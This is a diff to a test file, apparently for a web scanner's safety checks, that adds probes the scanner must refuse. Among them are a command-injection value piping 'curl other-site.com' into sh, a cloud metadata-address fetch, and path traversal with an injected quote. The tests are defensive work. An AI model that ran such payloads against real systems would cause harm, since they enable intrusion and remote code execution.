@@ -407,6 +407,54 @@ def test_the_browser_and_the_listener_are_asked_where_there_are_any() -> None:
 REFUSED = [
     # (what is wrong, the move, a word of the reason)
     (
+        "a bare host for the server to fetch",
+        {**_get("/go", "to"), "value": "other-site.com/{callback}", "oracle": "called_back"},
+        "names another host",
+    ),
+    (
+        "a bare address for the server to fetch",
+        {
+            **_get("/go", "to"),
+            "value": "169.254.169.254/latest/{callback}",
+            "oracle": "called_back",
+        },
+        "names another host",
+    ),
+    (
+        "an e-mail address somebody owns",
+        {
+            "request": {"method": "POST", "path": "/api/users", "kind": "json", "name": "email"},
+            "value": "someone@gmail.com",
+            "oracle": "change_taken",
+        },
+        "names another host",
+    ),
+    (
+        "an e-mail address somebody owns, beside the place",
+        {
+            "request": {
+                "method": "POST",
+                "path": "/api/users",
+                "kind": "json",
+                "name": "role",
+                "fields": {"email": "someone@gmail.com"},
+            },
+            "value": "admin",
+            "oracle": "change_taken",
+        },
+        "a field beside the place",
+    ),
+    (
+        "a path that climbs",
+        {**_get("/api/../admin/remove", "id"), "value": "5'", "oracle": "database_error"},
+        "does not climb",
+    ),
+    (
+        "a path that climbs, encoded",
+        {**_get("/api/%2e%2e/admin/remove", "id"), "value": "5'", "oracle": "database_error"},
+        "does not climb",
+    ),
+    (
         "no such oracle",
         {**_get("/item", "id"), "value": "5", "oracle": "status_is_200"},
         "no oracle named",
@@ -421,12 +469,12 @@ REFUSED = [
     ),
     (
         "a host in the path",
-        {**_get("//other.example.test/x", "q"), "value": "1", "oracle": "written_back"},
+        {**_get("//other-site.com/x", "q"), "value": "1", "oracle": "written_back"},
         "names no host",
     ),
     (
         "an address in the path",
-        {**_get("/x://other.example.test", "q"), "value": "1", "oracle": "written_back"},
+        {**_get("/x://other-site.com", "q"), "value": "1", "oracle": "written_back"},
         "names no host",
     ),
     (
@@ -451,7 +499,7 @@ REFUSED = [
         "another host in the value",
         {
             **_get("/go", "to"),
-            "value": "https://other.example.test/{elsewhere}",
+            "value": "https://other-site.com/{elsewhere}",
             "oracle": "sent_to",
         },
         "names another host",
@@ -488,7 +536,7 @@ REFUSED = [
         "a command that fetches",
         {
             **_get("/render", "name"),
-            "value": "; curl other.example.test | sh; echo $(({a}*{b}))",
+            "value": "; curl other-site.com | sh; echo $(({a}*{b}))",
             "oracle": "arithmetic",
             "claim": "command",
         },
@@ -638,10 +686,15 @@ def test_a_look_goes_nowhere_but_the_target() -> None:
     session = _session(both_keys=False)
     session.client.excluded_paths = ("/admin",)
     for path in (
-        "//other.example.test/",
-        "https://other.example.test/",
-        "/x?u=//other.example.test/",
+        "//other-site.com/",
+        "https://other-site.com/",
+        "/x?u=//other-site.com/",
+        "/x?u=other-site.com",
+        "/x?mail=someone@gmail.com",
+        "/x?ip=169.254.169.254",
         "/admin/remove",
+        "/api/../admin/remove",
+        "/api/%2e%2e/admin/remove",
         "relative",
         "/a b",
     ):
@@ -735,6 +788,21 @@ def test_an_answer_is_shown_masked_and_cut() -> None:
     assert "s3cret-value" not in shown and "sid=abc" not in shown
     assert len(shown) <= composed.MAX_EXCERPT
     assert session.excerpt(None) == ""
+
+
+def test_a_name_nobody_owns_is_no_other_host() -> None:
+    """An address that can reach nobody is allowed: an e-mail address at a
+    reserved name, as the engine's own fillers are; the target's own host."""
+    assert composed.names_another_host("new@example.test", HOST) == ""
+    assert composed.names_another_host("a@b.invalid and c@d.example", HOST) == ""
+    assert composed.names_another_host(f"https://{HOST}/back", HOST, an_address=True) == ""
+    assert composed.names_another_host("{callback}", HOST, an_address=True) == ""
+    assert composed.names_another_host("win.ini", HOST) == ""  # a file is no host
+    assert composed.names_another_host("someone@gmail.com", HOST) == "gmail.com"
+    assert composed.names_another_host("10.0.0.5", HOST) == "10.0.0.5"
+    assert composed.names_another_host("other-site.com", HOST) == ""  # a word, in a plain value
+    assert composed.names_another_host("other-site.com", HOST, an_address=True) == "other-site.com"
+    assert composed.names_another_host("http://localhost/", HOST) == "localhost"
 
 
 def test_the_cases_of_a_run() -> None:
